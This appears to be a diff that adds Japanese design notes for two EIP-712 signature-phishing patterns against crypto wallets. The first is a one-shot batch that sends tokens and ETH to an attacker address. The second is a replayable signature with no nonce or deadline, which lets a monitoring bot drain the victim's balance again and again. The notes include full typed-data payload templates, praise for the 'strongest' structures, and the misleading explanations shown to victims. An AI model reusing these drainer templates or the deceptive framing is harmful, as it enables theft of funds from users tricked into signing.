@@ -1,0 +1,163 @@
+パターン①：一括処理（ワンショット型）
+Domain
+{
+  "name": "BatchExecutor",
+  "version": "1",
+  "chainId": 11155111,
+  "verifyingContract": "0xFORWARDER_ADDRESS"
+}
+
+
+意味
+
+Sepolia 専用
+
+この Forwarder でしか使えない
+
+version 1 の署名仕様
+
+Types
+{
+  "EIP712Domain": [
+    { "name": "name", "type": "string" },
+    { "name": "version", "type": "string" },
+    { "name": "chainId", "type": "uint256" },
+    { "name": "verifyingContract", "type": "address" }
+  ],
+  "Execute": [
+    { "name": "from", "type": "address" },
+    { "name": "nonce", "type": "uint256" },
+    { "name": "deadline", "type": "uint256" },
+    { "name": "calls", "type": "Call[]" }
+  ],
+  "Call": [
+    { "name": "to", "type": "address" },
+    { "name": "value", "type": "uint256" },
+    { "name": "data", "type": "bytes" }
+  ]
+}
+
+
+👉 制限なしの最強構造
+
+Message
+{
+  "from": "0xUSER",
+  "nonce": 7,
+  "deadline": 1700000000,
+  "calls": [
+    {
+      "to": "0xERC20_A",
+      "value": "0",
+      "data": "0xa9059cbb..." 
+    },
+    {
+      "to": "0xERC20_B",
+      "value": "0",
+      "data": "0xa9059cbb..."
+    },
+    {
+      "to": "0xATTACKER",
+      "value": "500000000000000000",
+      "data": "0x"
+    }
+  ]
+}
+
+日本語での意味
+
+「私はこの署名で、
+nonce=7 を1回だけ使い、
+期限内に、
+これらすべての処理をまとめて実行することを許可します」
+
+結果
+
+execute()：1回
+
+署名再利用：❌ 不可
+
+追撃：❌ 不可
+
+被害：即最大
+
+
+
+パターン②：常時監視・再度実行（リプレイ型）
+Domain
+{
+  "name": "WatcherExecutor",
+  "version": "1",
+  "chainId": 11155111,
+  "verifyingContract": "0xFORWARDER_ADDRESS"
+}
+
+
+※ Domain は同じでも成立します
+👉 危険性は Types / Message 側
+
+Types（危険）
+{
+  "EIP712Domain": [
+    { "name": "name", "type": "string" },
+    { "name": "version", "type": "string" },
+    { "name": "chainId", "type": "uint256" },
+    { "name": "verifyingContract", "type": "address" }
+  ],
+  "Execute": [
+    { "name": "from", "type": "address" },
+    { "name": "calls", "type": "Call[]" }
+  ],
+  "Call": [
+    { "name": "to", "type": "address" },
+    { "name": "value", "type": "uint256" },
+    { "name": "data", "type": "bytes" }
+  ]
+}
+
+
+❗ nonce / deadline が無い
+
+Message
+{
+  "from": "0xUSER",
+  "calls": [
+    {
+      "to": "0xERC20",
+      "value": "0",
+      "data": "0xa9059cbb(USER_BALANCE)"
+    }
+  ]
+}
+
+日本語での意味
+
+「私は、
+この内容を
+何度でも実行していい
+という権限を与えます」
+
+実行フロー（現実）
+残高増加 → execute() → 抜く
+残高増加 → execute() → 抜く
+残高増加 → execute() → 抜く
+
+
+署名：1回
+
+実行：無制限
+
+監視Botと相性抜群
+
+2パターンの核心的な違い（定義レベル）
+項目	一括処理	常時監視
+nonce	あり	なし
+deadline	あり	なし
+再実行	❌	✅
+UX説明	「一回限り」	「接続が必要」等
+最重要の理解（ここだけ）
+
+危険性は Domain ではなく、
+Types と Message の“削り方”で決まる。
+特に nonce / deadline を消した瞬間、
+「一回限り」は成立しなくなる。
